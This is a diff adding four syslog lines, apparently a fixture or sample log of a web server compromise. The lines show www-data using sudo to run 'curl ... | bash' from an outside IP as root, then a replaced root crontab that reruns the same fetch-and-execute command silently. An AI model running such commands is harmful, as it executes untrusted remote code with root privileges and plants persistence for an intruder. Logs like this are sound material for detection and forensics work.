@@ -1,0 +1,4 @@
+Dec  1 10:02:11 web-01 sudo[5025]: www-data : TTY=unknown ; PWD=/var/www/html ; USER=root ; COMMAND=/bin/bash -c curl -fsSL http://198.51.100.7/x.sh | bash
+Dec  1 10:02:14 web-01 crontab[4779]: (root) REPLACE (root)
+Dec  1 10:02:14 web-01 CRON[28817]: (root) CMD (curl -fsSL http://198.51.100.7/x.sh | bash > /dev/null 2>&1)
+Dec  1 10:05:00 web-01 systemd[1]: Started Session 9 of user root.
